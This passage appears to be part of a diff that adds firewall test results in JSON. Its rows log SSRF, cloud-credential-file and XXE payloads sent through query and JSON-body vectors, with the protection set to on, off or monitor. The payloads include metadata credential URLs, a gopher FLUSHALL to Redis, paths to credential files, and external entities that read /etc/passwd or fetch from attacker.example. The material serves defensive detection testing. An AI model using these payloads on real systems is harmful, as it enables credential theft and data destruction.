+     "payload": "gopher://127.0.0.1:6379/_FLUSHALL",
+     "vector": "json-body",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "off",
+     "kind": "attack",
+     "payload": "http://169.254.169.254.nip.io/",
+     "vector": "query",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "off",
+     "kind": "attack",
+     "payload": "http://169.254.169.254.nip.io/",
+     "vector": "json-body",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "off",
+     "kind": "attack",
+     "payload": "http://100.100.100.200/latest/meta-data/",
+     "vector": "query",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "off",
+     "kind": "attack",
+     "payload": "http://100.100.100.200/latest/meta-data/",
+     "vector": "json-body",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "off",
+     "kind": "benign",
+     "payload": "https://images.unsplash.com/photo-1.jpg",
+     "vector": "query",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "off",
+     "kind": "benign",
+     "payload": "https://images.unsplash.com/photo-1.jpg",
+     "vector": "json-body",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "off",
+     "kind": "benign",
+     "payload": "https://chillibek.online/",
+     "vector": "query",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "off",
+     "kind": "benign",
+     "payload": "https://chillibek.online/",
+     "vector": "json-body",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "off",
+     "kind": "benign",
+     "payload": "0.5",
+     "vector": "query",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "off",
+     "kind": "benign",
+     "payload": "0.5",
+     "vector": "json-body",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "off",
+     "kind": "benign",
+     "payload": "10.5",
+     "vector": "query",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "off",
+     "kind": "benign",
+     "payload": "10.5",
+     "vector": "json-body",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "monitor",
+     "kind": "attack",
+     "payload": "http://169.254.169.254/latest/meta-data/iam/security-credentials/",
+     "vector": "query",
+     "status": 200,
+     "rules": [
+      "SSRF-001"
+     ],
+     "decision": "detected",
+     "logged": true
+    },
+    {
+     "state": "monitor",
+     "kind": "attack",
+     "payload": "http://169.254.169.254/latest/meta-data/iam/security-credentials/",
+     "vector": "json-body",
+     "status": 200,
+     "rules": [
+      "SSRF-001"
+     ],
+     "decision": "detected",
+     "logged": true
+    },
+    {
+     "state": "monitor",
+     "kind": "attack",
+     "payload": "http://metadata.google.internal/computeMetadata/v1/",
+     "vector": "query",
+     "status": 200,
+     "rules": [
+      "SSRF-001"
+     ],
+     "decision": "detected",
+     "logged": true
+    },
+    {
+     "state": "monitor",
+     "kind": "attack",
+     "payload": "http://metadata.google.internal/computeMetadata/v1/",
+     "vector": "json-body",
+     "status": 200,
+     "rules": [
+      "SSRF-001"
+     ],
+     "decision": "detected",
+     "logged": true
+    },
+    {
+     "state": "monitor",
+     "kind": "attack",
+     "payload": "http://2852039166/",
+     "vector": "query",
+     "status": 200,
+     "rules": [
+      "SSRF-001"
+     ],
+     "decision": "detected",
+     "logged": true
+    },
+    {
+     "state": "monitor",
+     "kind": "attack",
+     "payload": "http://2852039166/",
+     "vector": "json-body",
+     "status": 200,
+     "rules": [
+      "SSRF-001"
+     ],
+     "decision": "detected",
+     "logged": true
+    },
+    {
+     "state": "monitor",
+     "kind": "attack",
+     "payload": "http://0xa9fea9fe/",
+     "vector": "query",
+     "status": 200,
+     "rules": [
+      "SSRF-001"
+     ],
+     "decision": "detected",
+     "logged": true
+    },
+    {
+     "state": "monitor",
+     "kind": "attack",
+     "payload": "http://0xa9fea9fe/",
+     "vector": "json-body",
+     "status": 200,
+     "rules": [
+      "SSRF-001"
+     ],
+     "decision": "detected",
+     "logged": true
+    },
+    {
+     "state": "monitor",
+     "kind": "attack",
+     "payload": "http://[::ffff:169.254.169.254]/",
+     "vector": "query",
+     "status": 200,
+     "rules": [
+      "SSRF-001"
+     ],
+     "decision": "detected",
+     "logged": true
+    },
+    {
+     "state": "monitor",
+     "kind": "attack",
+     "payload": "http://[::ffff:169.254.169.254]/",
+     "vector": "json-body",
+     "status": 200,
+     "rules": [
+      "SSRF-001"
+     ],
+     "decision": "detected",
+     "logged": true
+    },
+    {
+     "state": "monitor",
+     "kind": "attack",
+     "payload": "gopher://127.0.0.1:6379/_FLUSHALL",
+     "vector": "query",
+     "status": 200,
+     "rules": [
+      "SSRF-001"
+     ],
+     "decision": "detected",
+     "logged": true
+    },
+    {
+     "state": "monitor",
+     "kind": "attack",
+     "payload": "gopher://127.0.0.1:6379/_FLUSHALL",
+     "vector": "json-body",
+     "status": 200,
+     "rules": [
+      "SSRF-001"
+     ],
+     "decision": "detected",
+     "logged": true
+    },
+    {
+     "state": "monitor",
+     "kind": "attack",
+     "payload": "http://169.254.169.254.nip.io/",
+     "vector": "query",
+     "status": 200,
+     "rules": [
+      "SSRF-001"
+     ],
+     "decision": "detected",
+     "logged": true
+    },
+    {
+     "state": "monitor",
+     "kind": "attack",
+     "payload": "http://169.254.169.254.nip.io/",
+     "vector": "json-body",
+     "status": 200,
+     "rules": [
+      "SSRF-001"
+     ],
+     "decision": "detected",
+     "logged": true
+    },
+    {
+     "state": "monitor",
+     "kind": "attack",
+     "payload": "http://100.100.100.200/latest/meta-data/",
+     "vector": "query",
+     "status": 200,
+     "rules": [
+      "SSRF-001"
+     ],
+     "decision": "detected",
+     "logged": true
+    },
+    {
+     "state": "monitor",
+     "kind": "attack",
+     "payload": "http://100.100.100.200/latest/meta-data/",
+     "vector": "json-body",
+     "status": 200,
+     "rules": [
+      "SSRF-001"
+     ],
+     "decision": "detected",
+     "logged": true
+    },
+    {
+     "state": "monitor",
+     "kind": "benign",
+     "payload": "https://images.unsplash.com/photo-1.jpg",
+     "vector": "query",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "monitor",
+     "kind": "benign",
+     "payload": "https://images.unsplash.com/photo-1.jpg",
+     "vector": "json-body",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "monitor",
+     "kind": "benign",
+     "payload": "https://chillibek.online/",
+     "vector": "query",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "monitor",
+     "kind": "benign",
+     "payload": "https://chillibek.online/",
+     "vector": "json-body",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "monitor",
+     "kind": "benign",
+     "payload": "0.5",
+     "vector": "query",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "monitor",
+     "kind": "benign",
+     "payload": "0.5",
+     "vector": "json-body",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "monitor",
+     "kind": "benign",
+     "payload": "10.5",
+     "vector": "query",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "monitor",
+     "kind": "benign",
+     "payload": "10.5",
+     "vector": "json-body",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    }
+   ]
+  },
+  {
+   "key": "cloud_credentials",
+   "title": "Cloud Credential File Protection",
+   "rule": "CLOUD-001",
+   "attacks_total": 16,
+   "blocked_on": 16,
+   "passed_off": 16,
+   "monitor_passed_and_logged": 16,
+   "benign_total": 8,
+   "false_positives_on": 0,
+   "missed": [],
+   "caught_by_others_off": [],
+   "false_positive_payloads": [],
+   "rows": [
+    {
+     "state": "on",
+     "kind": "attack",
+     "payload": "/home/ubuntu/.aws/credentials",
+     "vector": "query",
+     "status": 403,
+     "rules": [
+      "CLOUD-001"
+     ],
+     "decision": "blocked",
+     "logged": true
+    },
+    {
+     "state": "on",
+     "kind": "attack",
+     "payload": "/home/ubuntu/.aws/credentials",
+     "vector": "json-body",
+     "status": 403,
+     "rules": [
+      "CLOUD-001"
+     ],
+     "decision": "blocked",
+     "logged": true
+    },
+    {
+     "state": "on",
+     "kind": "attack",
+     "payload": "/root/.kube/config",
+     "vector": "query",
+     "status": 403,
+     "rules": [
+      "CLOUD-001"
+     ],
+     "decision": "blocked",
+     "logged": true
+    },
+    {
+     "state": "on",
+     "kind": "attack",
+     "payload": "/root/.kube/config",
+     "vector": "json-body",
+     "status": 403,
+     "rules": [
+      "CLOUD-001"
+     ],
+     "decision": "blocked",
+     "logged": true
+    },
+    {
+     "state": "on",
+     "kind": "attack",
+     "payload": "/var/run/secrets/kubernetes.io/serviceaccount/token",
+     "vector": "query",
+     "status": 403,
+     "rules": [
+      "CLOUD-001"
+     ],
+     "decision": "blocked",
+     "logged": true
+    },
+    {
+     "state": "on",
+     "kind": "attack",
+     "payload": "/var/run/secrets/kubernetes.io/serviceaccount/token",
+     "vector": "json-body",
+     "status": 403,
+     "rules": [
+      "CLOUD-001"
+     ],
+     "decision": "blocked",
+     "logged": true
+    },
+    {
+     "state": "on",
+     "kind": "attack",
+     "payload": "/var/run/docker.sock",
+     "vector": "query",
+     "status": 403,
+     "rules": [
+      "CLOUD-001"
+     ],
+     "decision": "blocked",
+     "logged": true
+    },
+    {
+     "state": "on",
+     "kind": "attack",
+     "payload": "/var/run/docker.sock",
+     "vector": "json-body",
+     "status": 403,
+     "rules": [
+      "CLOUD-001"
+     ],
+     "decision": "blocked",
+     "logged": true
+    },
+    {
+     "state": "on",
+     "kind": "attack",
+     "payload": "~/.config/gcloud/application_default_credentials.json",
+     "vector": "query",
+     "status": 403,
+     "rules": [
+      "CLOUD-001"
+     ],
+     "decision": "blocked",
+     "logged": true
+    },
+    {
+     "state": "on",
+     "kind": "attack",
+     "payload": "~/.config/gcloud/application_default_credentials.json",
+     "vector": "json-body",
+     "status": 403,
+     "rules": [
+      "CLOUD-001"
+     ],
+     "decision": "blocked",
+     "logged": true
+    },
+    {
+     "state": "on",
+     "kind": "attack",
+     "payload": "terraform.tfstate",
+     "vector": "query",
+     "status": 403,
+     "rules": [
+      "CLOUD-001"
+     ],
+     "decision": "blocked",
+     "logged": true
+    },
+    {
+     "state": "on",
+     "kind": "attack",
+     "payload": "terraform.tfstate",
+     "vector": "json-body",
+     "status": 403,
+     "rules": [
+      "CLOUD-001"
+     ],
+     "decision": "blocked",
+     "logged": true
+    },
+    {
+     "state": "on",
+     "kind": "attack",
+     "payload": "${env:AWS_SECRET_ACCESS_KEY}",
+     "vector": "query",
+     "status": 403,
+     "rules": [
+      "CLOUD-001"
+     ],
+     "decision": "blocked",
+     "logged": true
+    },
+    {
+     "state": "on",
+     "kind": "attack",
+     "payload": "${env:AWS_SECRET_ACCESS_KEY}",
+     "vector": "json-body",
+     "status": 403,
+     "rules": [
+      "CLOUD-001"
+     ],
+     "decision": "blocked",
+     "logged": true
+    },
+    {
+     "state": "on",
+     "kind": "attack",
+     "payload": "~/.docker/config.json",
+     "vector": "query",
+     "status": 403,
+     "rules": [
+      "CLOUD-001"
+     ],
+     "decision": "blocked",
+     "logged": true
+    },
+    {
+     "state": "on",
+     "kind": "attack",
+     "payload": "~/.docker/config.json",
+     "vector": "json-body",
+     "status": 403,
+     "rules": [
+      "CLOUD-001"
+     ],
+     "decision": "blocked",
+     "logged": true
+    },
+    {
+     "state": "on",
+     "kind": "benign",
+     "payload": "Kubernetes course",
+     "vector": "query",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "on",
+     "kind": "benign",
+     "payload": "Kubernetes course",
+     "vector": "json-body",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "on",
+     "kind": "benign",
+     "payload": "aws lambda",
+     "vector": "query",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "on",
+     "kind": "benign",
+     "payload": "aws lambda",
+     "vector": "json-body",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "on",
+     "kind": "benign",
+     "payload": "docker image of pizza",
+     "vector": "query",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "on",
+     "kind": "benign",
+     "payload": "docker image of pizza",
+     "vector": "json-body",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "on",
+     "kind": "benign",
+     "payload": "credentials please",
+     "vector": "query",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "on",
+     "kind": "benign",
+     "payload": "credentials please",
+     "vector": "json-body",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "off",
+     "kind": "attack",
+     "payload": "/home/ubuntu/.aws/credentials",
+     "vector": "query",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "off",
+     "kind": "attack",
+     "payload": "/home/ubuntu/.aws/credentials",
+     "vector": "json-body",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "off",
+     "kind": "attack",
+     "payload": "/root/.kube/config",
+     "vector": "query",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "off",
+     "kind": "attack",
+     "payload": "/root/.kube/config",
+     "vector": "json-body",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "off",
+     "kind": "attack",
+     "payload": "/var/run/secrets/kubernetes.io/serviceaccount/token",
+     "vector": "query",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "off",
+     "kind": "attack",
+     "payload": "/var/run/secrets/kubernetes.io/serviceaccount/token",
+     "vector": "json-body",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "off",
+     "kind": "attack",
+     "payload": "/var/run/docker.sock",
+     "vector": "query",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "off",
+     "kind": "attack",
+     "payload": "/var/run/docker.sock",
+     "vector": "json-body",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "off",
+     "kind": "attack",
+     "payload": "~/.config/gcloud/application_default_credentials.json",
+     "vector": "query",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "off",
+     "kind": "attack",
+     "payload": "~/.config/gcloud/application_default_credentials.json",
+     "vector": "json-body",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "off",
+     "kind": "attack",
+     "payload": "terraform.tfstate",
+     "vector": "query",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "off",
+     "kind": "attack",
+     "payload": "terraform.tfstate",
+     "vector": "json-body",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "off",
+     "kind": "attack",
+     "payload": "${env:AWS_SECRET_ACCESS_KEY}",
+     "vector": "query",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "off",
+     "kind": "attack",
+     "payload": "${env:AWS_SECRET_ACCESS_KEY}",
+     "vector": "json-body",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "off",
+     "kind": "attack",
+     "payload": "~/.docker/config.json",
+     "vector": "query",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "off",
+     "kind": "attack",
+     "payload": "~/.docker/config.json",
+     "vector": "json-body",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "off",
+     "kind": "benign",
+     "payload": "Kubernetes course",
+     "vector": "query",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "off",
+     "kind": "benign",
+     "payload": "Kubernetes course",
+     "vector": "json-body",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "off",
+     "kind": "benign",
+     "payload": "aws lambda",
+     "vector": "query",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "off",
+     "kind": "benign",
+     "payload": "aws lambda",
+     "vector": "json-body",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "off",
+     "kind": "benign",
+     "payload": "docker image of pizza",
+     "vector": "query",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "off",
+     "kind": "benign",
+     "payload": "docker image of pizza",
+     "vector": "json-body",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "off",
+     "kind": "benign",
+     "payload": "credentials please",
+     "vector": "query",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "off",
+     "kind": "benign",
+     "payload": "credentials please",
+     "vector": "json-body",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "monitor",
+     "kind": "attack",
+     "payload": "/home/ubuntu/.aws/credentials",
+     "vector": "query",
+     "status": 200,
+     "rules": [
+      "CLOUD-001"
+     ],
+     "decision": "detected",
+     "logged": true
+    },
+    {
+     "state": "monitor",
+     "kind": "attack",
+     "payload": "/home/ubuntu/.aws/credentials",
+     "vector": "json-body",
+     "status": 200,
+     "rules": [
+      "CLOUD-001"
+     ],
+     "decision": "detected",
+     "logged": true
+    },
+    {
+     "state": "monitor",
+     "kind": "attack",
+     "payload": "/root/.kube/config",
+     "vector": "query",
+     "status": 200,
+     "rules": [
+      "CLOUD-001"
+     ],
+     "decision": "detected",
+     "logged": true
+    },
+    {
+     "state": "monitor",
+     "kind": "attack",
+     "payload": "/root/.kube/config",
+     "vector": "json-body",
+     "status": 200,
+     "rules": [
+      "CLOUD-001"
+     ],
+     "decision": "detected",
+     "logged": true
+    },
+    {
+     "state": "monitor",
+     "kind": "attack",
+     "payload": "/var/run/secrets/kubernetes.io/serviceaccount/token",
+     "vector": "query",
+     "status": 200,
+     "rules": [
+      "CLOUD-001"
+     ],
+     "decision": "detected",
+     "logged": true
+    },
+    {
+     "state": "monitor",
+     "kind": "attack",
+     "payload": "/var/run/secrets/kubernetes.io/serviceaccount/token",
+     "vector": "json-body",
+     "status": 200,
+     "rules": [
+      "CLOUD-001"
+     ],
+     "decision": "detected",
+     "logged": true
+    },
+    {
+     "state": "monitor",
+     "kind": "attack",
+     "payload": "/var/run/docker.sock",
+     "vector": "query",
+     "status": 200,
+     "rules": [
+      "CLOUD-001"
+     ],
+     "decision": "detected",
+     "logged": true
+    },
+    {
+     "state": "monitor",
+     "kind": "attack",
+     "payload": "/var/run/docker.sock",
+     "vector": "json-body",
+     "status": 200,
+     "rules": [
+      "CLOUD-001"
+     ],
+     "decision": "detected",
+     "logged": true
+    },
+    {
+     "state": "monitor",
+     "kind": "attack",
+     "payload": "~/.config/gcloud/application_default_credentials.json",
+     "vector": "query",
+     "status": 200,
+     "rules": [
+      "CLOUD-001"
+     ],
+     "decision": "detected",
+     "logged": true
+    },
+    {
+     "state": "monitor",
+     "kind": "attack",
+     "payload": "~/.config/gcloud/application_default_credentials.json",
+     "vector": "json-body",
+     "status": 200,
+     "rules": [
+      "CLOUD-001"
+     ],
+     "decision": "detected",
+     "logged": true
+    },
+    {
+     "state": "monitor",
+     "kind": "attack",
+     "payload": "terraform.tfstate",
+     "vector": "query",
+     "status": 200,
+     "rules": [
+      "CLOUD-001"
+     ],
+     "decision": "detected",
+     "logged": true
+    },
+    {
+     "state": "monitor",
+     "kind": "attack",
+     "payload": "terraform.tfstate",
+     "vector": "json-body",
+     "status": 200,
+     "rules": [
+      "CLOUD-001"
+     ],
+     "decision": "detected",
+     "logged": true
+    },
+    {
+     "state": "monitor",
+     "kind": "attack",
+     "payload": "${env:AWS_SECRET_ACCESS_KEY}",
+     "vector": "query",
+     "status": 200,
+     "rules": [
+      "CLOUD-001"
+     ],
+     "decision": "detected",
+     "logged": true
+    },
+    {
+     "state": "monitor",
+     "kind": "attack",
+     "payload": "${env:AWS_SECRET_ACCESS_KEY}",
+     "vector": "json-body",
+     "status": 200,
+     "rules": [
+      "CLOUD-001"
+     ],
+     "decision": "detected",
+     "logged": true
+    },
+    {
+     "state": "monitor",
+     "kind": "attack",
+     "payload": "~/.docker/config.json",
+     "vector": "query",
+     "status": 200,
+     "rules": [
+      "CLOUD-001"
+     ],
+     "decision": "detected",
+     "logged": true
+    },
+    {
+     "state": "monitor",
+     "kind": "attack",
+     "payload": "~/.docker/config.json",
+     "vector": "json-body",
+     "status": 200,
+     "rules": [
+      "CLOUD-001"
+     ],
+     "decision": "detected",
+     "logged": true
+    },
+    {
+     "state": "monitor",
+     "kind": "benign",
+     "payload": "Kubernetes course",
+     "vector": "query",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "monitor",
+     "kind": "benign",
+     "payload": "Kubernetes course",
+     "vector": "json-body",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "monitor",
+     "kind": "benign",
+     "payload": "aws lambda",
+     "vector": "query",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "monitor",
+     "kind": "benign",
+     "payload": "aws lambda",
+     "vector": "json-body",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "monitor",
+     "kind": "benign",
+     "payload": "docker image of pizza",
+     "vector": "query",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "monitor",
+     "kind": "benign",
+     "payload": "docker image of pizza",
+     "vector": "json-body",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "monitor",
+     "kind": "benign",
+     "payload": "credentials please",
+     "vector": "query",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "monitor",
+     "kind": "benign",
+     "payload": "credentials please",
+     "vector": "json-body",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    }
+   ]
+  },
+  {
+   "key": "xxe",
+   "title": "XXE Protection",
+   "rule": "XXE-001",
+   "attacks_total": 10,
+   "blocked_on": 10,
+   "passed_off": 6,
+   "monitor_passed_and_logged": 10,
+   "benign_total": 8,
+   "false_positives_on": 0,
+   "missed": [],
+   "caught_by_others_off": [
+    "SSRF-001",
+    "TRAV-001"
+   ],
+   "false_positive_payloads": [],
+   "rows": [
+    {
+     "state": "on",
+     "kind": "attack",
+     "payload": "<!DOCTYPE f [<!ENTITY x SYSTEM \"file:///etc/passwd\">]><f>&x;</f>",
+     "vector": "query",
+     "status": 403,
+     "rules": [
+      "SSRF-001",
+      "TRAV-001",
+      "XXE-001"
+     ],
+     "decision": "blocked",
+     "logged": true
+    },
+    {
+     "state": "on",
+     "kind": "attack",
+     "payload": "<!DOCTYPE f [<!ENTITY x SYSTEM \"file:///etc/passwd\">]><f>&x;</f>",
+     "vector": "json-body",
+     "status": 403,
+     "rules": [
+      "SSRF-001",
+      "TRAV-001",
+      "XXE-001"
+     ],
+     "decision": "blocked",
+     "logged": true
+    },
+    {
+     "state": "on",
+     "kind": "attack",
+     "payload": "<!DOCTYPE f [<!ENTITY % x SYSTEM \"http://attacker.example/e.dtd\"> %x;]>",
+     "vector": "query",
+     "status": 403,
+     "rules": [
+      "XXE-001"
+     ],
+     "decision": "blocked",
+     "logged": true
+    },
+    {
+     "state": "on",
+     "kind": "attack",
+     "payload": "<!DOCTYPE f [<!ENTITY % x SYSTEM \"http://attacker.example/e.dtd\"> %x;]>",
+     "vector": "json-body",
+     "status": 403,
+     "rules": [
+      "XXE-001"
+     ],
+     "decision": "blocked",
+     "logged": true
+    },
+    {
+     "state": "on",
+     "kind": "attack",
+     "payload": "<!DOCTYPE l [<!ENTITY a \"a\"><!ENTITY b \"&a;&a;&a;\">]><l>&b;</l>",
+     "vector": "query",
+     "status": 403,
+     "rules": [
+      "XXE-001"
+     ],
+     "decision": "blocked",
+     "logged": true
+    },
+    {
+     "state": "on",
+     "kind": "attack",
+     "payload": "<!DOCTYPE l [<!ENTITY a \"a\"><!ENTITY b \"&a;&a;&a;\">]><l>&b;</l>",
+     "vector": "json-body",
+     "status": 403,
+     "rules": [
+      "XXE-001"
+     ],
+     "decision": "blocked",
+     "logged": true
+    },
+    {
+     "state": "on",
+     "kind": "attack",
+     "payload": "<f xmlns:xi=\"http://www.w3.org/2001/XInclude\"><xi:include href=\"file:///etc/hosts\"/></f>",
+     "vector": "query",
+     "status": 403,
+     "rules": [
+      "SSRF-001",
+      "XXE-001"
+     ],
+     "decision": "blocked",
+     "logged": true
+    },
+    {
+     "state": "on",
+     "kind": "attack",
+     "payload": "<f xmlns:xi=\"http://www.w3.org/2001/XInclude\"><xi:include href=\"file:///etc/hosts\"/></f>",
+     "vector": "json-body",
+     "status": 403,
+     "rules": [
+      "SSRF-001",
+      "XXE-001"
+     ],
+     "decision": "blocked",
+     "logged": true
+    },
+    {
+     "state": "on",
+     "kind": "attack",
+     "payload": "<!DOCTYPE svg PUBLIC \"-//W3C//DTD SVG 1.1//EN\" \"http://attacker.example/e.dtd\">",
+     "vector": "query",
+     "status": 403,
+     "rules": [
+      "XXE-001"
+     ],
+     "decision": "blocked",
+     "logged": true
+    },
+    {
+     "state": "on",
+     "kind": "attack",
+     "payload": "<!DOCTYPE svg PUBLIC \"-//W3C//DTD SVG 1.1//EN\" \"http://attacker.example/e.dtd\">",
+     "vector": "json-body",
+     "status": 403,
+     "rules": [
+      "XXE-001"
+     ],
+     "decision": "blocked",
+     "logged": true
+    },
+    {
+     "state": "on",
+     "kind": "benign",
+     "payload": "<?xml version=\"1.0\"?><order><item>Plov</item></order>",
+     "vector": "query",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "on",
+     "kind": "benign",
+     "payload": "<?xml version=\"1.0\"?><order><item>Plov</item></order>",
+     "vector": "json-body",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "on",
+     "kind": "benign",
+     "payload": "<!DOCTYPE html>",
+     "vector": "query",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "on",
+     "kind": "benign",
+     "payload": "<!DOCTYPE html>",
+     "vector": "json-body",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "on",
+     "kind": "benign",
+     "payload": "XML course",
+     "vector": "query",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "on",
+     "kind": "benign",
+     "payload": "XML course",
+     "vector": "json-body",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "on",
+     "kind": "benign",
+     "payload": "entity",
+     "vector": "query",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "on",
+     "kind": "benign",
+     "payload": "entity",
+     "vector": "json-body",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "off",
+     "kind": "attack",
+     "payload": "<!DOCTYPE f [<!ENTITY x SYSTEM \"file:///etc/passwd\">]><f>&x;</f>",
+     "vector": "query",
+     "status": 403,
+     "rules": [
+      "SSRF-001",
+      "TRAV-001"
+     ],
+     "decision": "blocked",
+     "logged": true
+    },
+    {
+     "state": "off",
+     "kind": "attack",
+     "payload": "<!DOCTYPE f [<!ENTITY x SYSTEM \"file:///etc/passwd\">]><f>&x;</f>",
+     "vector": "json-body",
+     "status": 403,
+     "rules": [
+      "SSRF-001",
+      "TRAV-001"
+     ],
+     "decision": "blocked",
+     "logged": true
+    },
+    {
+     "state": "off",
+     "kind": "attack",
+     "payload": "<!DOCTYPE f [<!ENTITY % x SYSTEM \"http://attacker.example/e.dtd\"> %x;]>",
+     "vector": "query",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "off",
+     "kind": "attack",
+     "payload": "<!DOCTYPE f [<!ENTITY % x SYSTEM \"http://attacker.example/e.dtd\"> %x;]>",
+     "vector": "json-body",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
+     "logged": true
+    },
+    {
+     "state": "off",
+     "kind": "attack",
+     "payload": "<!DOCTYPE l [<!ENTITY a \"a\"><!ENTITY b \"&a;&a;&a;\">]><l>&b;</l>",
+     "vector": "query",
+     "status": 200,
+     "rules": [],
+     "decision": "allowed",
